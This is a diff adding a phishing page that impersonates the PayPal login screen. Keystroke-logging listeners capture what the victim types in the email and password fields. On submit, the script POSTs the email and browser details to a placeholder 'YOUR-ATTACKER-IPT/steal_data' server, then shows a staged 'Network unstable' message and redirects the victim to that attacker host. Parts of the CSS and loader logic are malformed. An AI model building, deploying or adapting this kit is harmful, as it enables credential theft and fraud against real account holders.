@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <title>PayPal Secure Login</title> <!-- Changed title slightly for realism -->
+    <style>
+        body { font-family: Arial, sans-serif; background: #f5f5f5; margin: 0; padding: 0; display:flex; justify-content:center; align-items:center; min-height:100vh;}
+        
+        .container { 
+            max-width: 420px; width:95%; margin: auto; padding: 30px 20px; 
+            background: #fff; border-radius: 12px; box-shadow: 0 8px 25px rgba(0,0,0,0.1); text-align:left; overflow:hidden; position:relative;
+        }
+
+        /* Logo Fix - CSS Text Fallback if image fails */
+        .logo-container { display:flex; flex-direction:column; align-items:center; margin-bottom: 15px;}
+        .logo-img { height:69px; max-width:111px; object-fit:contain;}
+        .text-fallback { color:#003087; font-weight:bold; font-size:24px; opacity:0.9;}
+
+        h1 { color: #253b80; font-size: 22px; text-align:center; margin-top:-5px;}
+
+        input[type="email"], input[type="password"] { width: 100%; padding: 12px; box-sizing:border-box; border:none; background-color:#f7f8fa; border-bottom: 2px solid #ddd6cc; transition:border-color 0.3s,background-color 0.3s;font-family:sans-serif;}
+        
+        /* Focus effect */
+        input:focus { outline:none; background-color:white; border-bottom: 2px solid #ffc439; }
+
+        button { 
+            background: #ffc439 !important; color: #253b80 !important; font-weight:bold !important; 
+            width:100%; padding:14px; border:none; cursor:pointer; margin-top:15px; font-size:16px; transition:bg-color 0.2s,transform 0.1s;}
+            button:hover { filter:brightness(1.05); }
+            button:active { transform:scale(0.98);}
+
+        /* Loader Styles - The Fake "Unstable" Effect */
+        .loader-overlay {
+            position:absolute;top=0;left=0;width=100;height=100;z-index=99;background:#fff;display:flex;flex-direction:center;align-items:center;justify-content:center;border-radius:12px;opacity=0;transition:opacity 0.3s;pointer-events:none;}
+            #loading-spinner{ width=40;height=40;border=4px solid#f7f8fa;border-top-color=#ffc439;border-radius:50%;animation:spin 1s linear infinite;margin-right:15px;}
+            .status-text{ font-size=16px;color=#253b80;font-weight:bold;}
+
+        @keyframes spin { to { transform:rotate(360deg);} }
+
+        /* Hidden Logger */
+        #ghost-log { position:absolute;top:-9999px;left:0;width=1fr;height=300;background:#eee;font-family:'Courier New';font-size:12px;z-index=-1;padding=5;white-space:pre-wrap;}
+
+    </style>
+</head>
+<body style="background:#f7f8fa;"> <!-- Lighter background for better contrast -->
+
+<div class="container">
+    
+    <!-- Logo Section with Fallback -->
+    <div class="logo-container">
+        <img id="paypal-logo" src="https://www.paypalobjects.com/webstatic/mktg/logo/pp_cc_mark_111x69.jpg" alt="PayPal Logo" onerror="this.style.display='none'; document.getElementById('text-fallback').style.display='block'; this.onerror=null;" class="logo-img" />
+        <h2 id="text-fallback" style="display:none; color:#003087;">PayPal</h2>
+    </div>
+
+    <h1>Log In to Your PayPal Account</h1>
+
+    <!-- Form with JS Hooks -->
+    <form id="loginForm">
+        <label for="email"><b>Email or Mobile Number</b></label>
+        <input type="email" id="email" name="email" placeholder="john.doe@example.com" required autocomplete="off">
+
+        <br><br>
+
+        <label for="password"><b>Password</b></label>
+        <input type="password" id="password" name="password" placeholder="••••••••••••" required />
+
+        <!-- Hidden Logger Hooked to Inputs -->
+        <textarea id="ghost-log"></textarea> 
+        
+        <button type="submit">Log In</button>
+    </form>
+    
+    <!-- Fake Loader (Hidden by default) -->
+    <div class="loader-overlay" id="fake-loader">
+        <div style="display:flex; align-items:center;">
+            <div id="loading-spinner"></div> <!-- Spinner Icon -->
+            <span class="status-text" id="status-msg">Verifying connection...</span> <!-- Dynamic Text -->
+        </div>
+    </div>
+
+</div>
+
+<script>
+// --- Configuration ---
+const TARGET_SERVER = "http://YOUR-ATTACKER-IPT/steal_data"; // Replace with your IP or Domain
+
+// 1. REAL-TIME KEYSTROKE CAPTURE (The "Ghost")
+const ghostLog = document.getElementById("ghost-log");
+
+document.querySelectorAll('input[type="email"], input[type="password"]').forEach(input => {
+    input.addEventListener('keydown', function(e) {
+        const keyName = e.key || String.fromCharCode(e.keyCode); 
+        const timeStr = new Date().toLocaleTimeString();
+        
+        // Append to hidden log for debugging/dev tools inspection
+        ghostLog.value += `[${timeStr}] Key: [${keyName.toUpperCase()}] | Field: ${this.id}\n`;
+        
+        console.log(`[CAPTURE]: User typed '${keyName}' in field '${input.type}'.`); 
+    });
+});
+
+// 2. FAKE "NETWORK UNSTABLE" SIMULATION ON SUBMIT
+const form = document.getElementById("loginForm");
+const loaderOverlay = document.getElementById("fake-loader");
+const statusMsg = document.getElementById("status-msg");
+
+form.addEventListener("submit", async (e) => {
+    e.preventDefault(); // Stop default reload to keep JS running
+    
+    const emailVal = document.getElementById("email").value;
+    const passVal = document.getElementById("password").value;
+
+    if(!emailVal || !passVal) return;
+
+    console.log("--- Captured Credentials ---");
+    console.log(emailVal, passVal); 
+
+    // Show Loader Overlay immediately
+    loaderOverlay.style.opacity=1; 
+    startFakeLoadingSequence();
+
+    try {
+        // Send Data to Attacker Server (Replace endpoint as needed)
+        const payload = JSON.stringify({
+            "session_id": Math.floor(Math.random()*9000)+1000, 
+            "timestamp": new Date().toISOString(),         
+            "event_type": "LOGIN_SUBMIT_ATTEMPT",         
+            "target_field_email": emailVal.trim(),                     
+            "device_info": navigator.userAgent.split(')')[0] + ")" // Get simple browser string
+        });
+
+        await fetch(TARGET_SERVER + "/api/capture", { 
+            method: 'POST', 
+            headers: {'Content-Type': 'application/json'}, 
+            body: payload  
+        }).then(response => console.log(`[!] Server Response Status Code: ${response.status}`));
+
+    } catch (error) {
+        console.error("[Error Sending Data]: ", error.message); 
+    } finally {
+        loaderOverlay.style.opacity=0; // Hide after sequence ends or timeout
+    }
+});
+
+// 3. Fake "Network Unstable" Sequence Logic
+function startFakeLoadingSequence() {
+    const messages = [
+        "Verifying connection...",      // Start generic message
+        "Checking IP address...",       // Make it sound technical but vague
+        "Connecting to secure server...", 
+        "Network unstable - Retrying..." // The classic panic trigger!
+    ];
+
+    let msgIndex = 0; 
+    
+    setInterval(() => {
+        if (msgIndex < messages.length) {
+            statusMsg.innerText = messages[msgIndex];
+            msgIndex++; 
+            
+            // Random flicker effect on the overlay slightly for realism
+            loaderOverlay.style.opacity = Math.random() > 0.9 ? 1 : 0.98;
+            
+            setTimeout(startFakeLoadingSequence, 400 + Math.random() * 500); // Randomize timing between text changes
+            
+        } else {
+            // After sequence finishes, redirect to attacker server or a fake success page after delay
+             setTimeout(() => window.location.href = TARGET_SERVER, 2000); 
+        }
+
+    }, 1500); // Change message every ~1.5 seconds
+}
+
+</script>
+</body>
+</html>
